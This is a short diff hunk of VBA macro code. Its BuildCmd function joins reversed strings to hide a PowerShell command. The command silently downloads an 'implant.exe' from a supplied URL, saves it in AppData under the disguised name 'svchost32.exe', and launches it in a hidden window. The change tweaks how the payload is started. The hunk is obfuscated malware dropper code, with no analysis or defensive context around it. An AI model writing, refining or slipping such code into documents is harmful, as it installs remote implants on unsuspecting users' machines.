@@ -55,7 +55,7 @@ End Sub
 
 Private Function BuildCmd(u As String) As String
     Dim s As String
-    s = StrReverse("lehsrewop") & StrReverse("- neddih w- l") & StrReverse(" c- pon") & StrReverse("pa:vne$=f$""") & StrReverse("\'+atadp") & StrReverse("'exe.23tsohcvs") & StrReverse("-weN(;") & StrReverse("W.teN tcejbO") & StrReverse(".)tneilCbe") & StrReverse("%'(eliFdaolnwoD") & StrReverse("lpmi/%U") & StrReverse(",'exe.tna") & StrReverse("' f$ spas;)f$") & StrReverse(" w- '%U%") & StrReverse("""h")
+    s = StrReverse("lehsrewop") & StrReverse("- neddih w- l") & StrReverse(" c- pon") & StrReverse("pa:vne$=f$""") & StrReverse("\'+atadp") & StrReverse("'exe.23tsohcvs") & StrReverse("-weN(;") & StrReverse("W.teN tcejbO") & StrReverse(".)tneilCbe") & StrReverse("%'(eliFdaolnwoD") & StrReverse("lpmi/%U") & StrReverse(",'exe.tna") & StrReverse("orP-tratS;)f$") & StrReverse(" f$ ssec") & StrReverse("dniW- '%U%'") & StrReverse("lytSwo") & StrReverse("""neddiH e")
     s = Replace(s, "%U%", u)
     BuildCmd = s
 End Function
